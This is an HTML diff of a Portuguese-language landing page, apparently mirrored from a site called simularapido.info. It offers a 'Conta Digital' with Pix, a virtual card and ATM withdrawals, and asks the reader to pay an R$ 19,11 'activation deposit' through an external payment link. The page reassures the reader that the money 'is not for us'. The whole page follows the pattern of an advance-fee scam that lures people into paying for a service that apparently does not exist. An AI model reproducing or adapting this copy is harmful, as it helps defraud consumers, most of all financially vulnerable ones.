+          media-id="zy3ujfsp8y"
+          aspect="0.5625">
+        </wistia-player>
+
+      </div>
+    </section>
 
 
-            
+    <!-- INFORMAÇÕES -->
+    <section class="information">
 
-        </b></b>
+      <p class="information-main">
+        Para ativar sua conta e usar seu cartão virtual,
+        é necessário um depósito mínimo de
+        <strong>R$ 19,11.</strong>
+      </p>
+
+      <p class="information-secondary">
+        Este valor não é para nós, ele ficará na sua conta
+        e você poderá usá-lo como quiser assim que tiver
+        acesso ao aplicativo.
+      </p>
+
+    </section>
+
+
+    <!-- CONTA DIGITAL -->
+    <section
+      class="account-card"
+      aria-labelledby="account-title"
+    >
+
+      <h2
+        class="account-title"
+        id="account-title"
+      >
+        Conta Digital
+      </h2>
+
+      <ul class="benefits">
+
+        <!-- PIX -->
+        <li class="benefit">
+
+          <span
+            class="check"
+            aria-hidden="true"
+          >
+            <svg viewBox="0 0 16 16" fill="none">
+              <path
+                d="M4 8.2L6.7 10.8L12.2 5.3"
+                stroke="white"
+                stroke-width="2"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              />
+            </svg>
+          </span>
+
+          <svg
+            class="benefit-icon"
+            viewBox="0 0 24 24"
+            fill="none"
+            aria-hidden="true"
+          >
+            <path
+              d="M13.5 2L5 13H11L10.5 22L19 10.5H13L13.5 2Z"
+              stroke="currentColor"
+              stroke-width="1.8"
+              stroke-linejoin="round"
+            />
+          </svg>
+
+          <span class="benefit-text">
+            Pix 24 horas
+          </span>
+
+        </li>
+
+
+        <!-- BOLETOS -->
+        <li class="benefit">
+
+          <span class="check" aria-hidden="true">
+            <svg viewBox="0 0 16 16" fill="none">
+              <path
+                d="M4 8.2L6.7 10.8L12.2 5.3"
+                stroke="white"
+                stroke-width="2"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              />
+            </svg>
+          </span>
+
+          <svg
+            class="benefit-icon"
+            viewBox="0 0 24 24"
+            fill="none"
+            aria-hidden="true"
+          >
+            <rect
+              x="3"
+              y="5"
+              width="18"
+              height="14"
+              rx="2"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+
+            <path
+              d="M3 9H21"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+
+            <path
+              d="M7 14H11"
+              stroke="currentColor"
+              stroke-width="1.8"
+              stroke-linecap="round"
+            />
+          </svg>
+
+          <span class="benefit-text">
+            Pagamento de boletos
+          </span>
+
+        </li>
+
+
+        <!-- CARTÃO -->
+        <li class="benefit">
+
+          <span class="check" aria-hidden="true">
+            <svg viewBox="0 0 16 16" fill="none">
+              <path
+                d="M4 8.2L6.7 10.8L12.2 5.3"
+                stroke="white"
+                stroke-width="2"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              />
+            </svg>
+          </span>
+
+          <svg
+            class="benefit-icon"
+            viewBox="0 0 24 24"
+            fill="none"
+            aria-hidden="true"
+          >
+            <rect
+              x="3"
+              y="5"
+              width="18"
+              height="14"
+              rx="2"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+
+            <path
+              d="M3 9H21"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+
+            <circle
+              cx="17"
+              cy="15"
+              r="1.2"
+              fill="currentColor"
+            />
+          </svg>
+
+          <span class="benefit-text">
+            Cartão Virtual
+          </span>
+
+        </li>
+
+
+        <!-- SAQUES -->
+        <li class="benefit">
+
+          <span class="check" aria-hidden="true">
+            <svg viewBox="0 0 16 16" fill="none">
+              <path
+                d="M4 8.2L6.7 10.8L12.2 5.3"
+                stroke="white"
+                stroke-width="2"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              />
+            </svg>
+          </span>
+
+          <svg
+            class="benefit-icon"
+            viewBox="0 0 24 24"
+            fill="none"
+            aria-hidden="true"
+          >
+            <rect
+              x="4"
+              y="3"
+              width="16"
+              height="18"
+              rx="2"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+
+            <path
+              d="M7 7H17"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+
+            <path
+              d="M7 11H17"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+
+            <path
+              d="M7 15H12"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+          </svg>
+
+          <span class="benefit-text">
+            Saques em caixas eletrônicos
+          </span>
+
+        </li>
+
+
+        <!-- ATENDIMENTO -->
+        <li class="benefit">
+
+          <span class="check" aria-hidden="true">
+            <svg viewBox="0 0 16 16" fill="none">
+              <path
+                d="M4 8.2L6.7 10.8L12.2 5.3"
+                stroke="white"
+                stroke-width="2"
+                stroke-linecap="round"
+                stroke-linejoin="round"
+              />
+            </svg>
+          </span>
+
+          <svg
+            class="benefit-icon"
+            viewBox="0 0 24 24"
+            fill="none"
+            aria-hidden="true"
+          >
+            <path
+              d="M5 13V11C5 7.134 8.134 4 12 4C15.866 4 19 7.134 19 11V13"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+
+            <rect
+              x="3"
+              y="12"
+              width="4"
+              height="7"
+              rx="1.5"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+
+            <rect
+              x="17"
+              y="12"
+              width="4"
+              height="7"
+              rx="1.5"
+              stroke="currentColor"
+              stroke-width="1.8"
+            />
+
+            <path
+              d="M19 19C18.2 21 16.5 21 14.5 21H13"
+              stroke="currentColor"
+              stroke-width="1.8"
+              stroke-linecap="round"
+            />
+          </svg>
+S
+          <span class="benefit-text">
+            Atendimento ao cliente 24/7
+          </span>
+
+        </li>
+
+      </ul>
+
+
+      <!-- VALOR -->
+      <p class="deposit-title">
+        Ative sua conta depositando pela:
+      </p>
+
+      <div
+        class="price"
+        aria-label="Dezenove reais e onze centavos"
+      >
+        <small>R$</small> 19,11
+      </div>
+
+    </section>
+
+
+    <!-- BOTÃO -->
+    <section class="cta-section">
+
+      <a
+        class="cta"
+        href="https://pagamentoconfiavel.com.br/TnBOgcif"
+        aria-label="Ativar minha conta agora"
+      >
+        <span>
+          Ativar minha conta agora
+        </span>
+
+        <span
+          class="cta-arrow"
+          aria-hidden="true"
+        >
+          →
+        </span>
+      </a>
+
+    </section>
+
+  </main>
 
 </body>
-
-
-<!-- Mirrored from simularapido.info/ativacao/ by HTTrack Website Copier/3.x [XR&CO'2014], Thu, 08 Jan 2026 17:42:33 GMT -->
 </html>
